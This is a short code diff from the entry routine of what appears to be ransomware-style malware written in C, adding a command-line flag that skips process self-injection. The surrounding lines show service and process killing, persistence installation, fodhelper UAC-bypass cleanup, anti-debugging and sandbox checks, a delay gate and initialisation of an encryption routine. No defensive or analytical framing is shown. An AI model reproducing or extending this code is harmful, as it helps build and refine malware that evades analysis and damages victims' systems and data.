@@ -880,7 +880,7 @@ void entry() {
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); ExitProcess(0); }
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
-    if (!_is_injected() && _inject_self()) ExitProcess(0);
+    if (!argz_option(na, av, L"noinj") && !_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
     _delay_gate(); _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
